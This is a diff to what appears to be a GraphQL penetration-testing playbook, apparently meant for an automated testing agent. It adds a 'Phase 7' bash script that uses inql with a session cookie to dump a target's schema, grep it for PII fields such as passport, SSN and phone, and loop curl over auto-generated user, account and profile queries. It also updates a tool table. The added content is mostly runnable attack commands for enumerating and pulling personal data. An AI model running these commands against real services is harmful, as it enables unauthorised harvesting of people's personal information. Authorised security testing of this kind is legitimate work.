@@ -168,14 +168,48 @@ wscat -c "wss://api.target.example.com/graphql" \
 # If you receive updates for users other than yourself → real-time PII stream
 ```
 
+## Phase 7: inql — automated GraphQL schema dump and PII field enumeration
+
+```bash
+SESSION="<your-session-cookie>"
+TARGET="https://target.example.com/graphql"
+
+# inql generates a full schema dump and finds potential attack paths
+inql -t "$TARGET" \
+    --header "Cookie: session=${SESSION}" \
+    -o /tmp/inql_output/ 2>/dev/null
+
+echo "=== inql output ==="
+ls /tmp/inql_output/
+
+# inql generates .graphql schema and attack queries
+# Check the schema dump for PII field names
+cat /tmp/inql_output/*.graphql 2>/dev/null | grep -iE \
+    "phone|email|mobile|address|id_card|national|passport|dob|birth|gender|name|ssn" | head -30
+
+# inql also generates pre-built queries for each type
+# Run the user/account/profile queries automatically
+ls /tmp/inql_output/query/ 2>/dev/null | grep -iE "user|account|profile|customer|member"
+
+# Try the auto-generated PII queries
+for query_file in /tmp/inql_output/query/*user* /tmp/inql_output/query/*account* /tmp/inql_output/query/*profile* 2>/dev/null; do
+    [ -f "$query_file" ] || continue
+    echo "=== Running: $(basename $query_file) ==="
+    curl -s -X POST "$TARGET" \
+        -H "Cookie: session=${SESSION}" \
+        -H "Content-Type: application/json" \
+        -d "{\"query\": \"$(cat $query_file | tr -d '\n' | sed 's/"/\\"/g')\"}" | jq . | head -20
+done
+```
+
 ## Tools
 
 | Tool | Use | Notes |
 |------|-----|-------|
 | curl + jq | Introspection, field testing, cross-account queries | Always available |
-| graphql-cop | GraphQL security audit (introspection, batching, DoS) | `pip install graphql-cop` |
-| InQL | GraphQL schema analysis and attack generation | Burp extension or standalone |
-| wscat / websocat | WebSocket subscription testing | `npm i -g wscat` |
+| inql | Automated GraphQL schema dump, PII field enumeration, attack query generation | Available after rebuild |
+| graphql-cop | GraphQL security audit (introspection, batching, DoS) | Available in image |
+| wscat | WebSocket subscription testing | Available in image |
 | ffuf | GraphQL endpoint path brute force | Available in image |
 
 ## Completion self-check
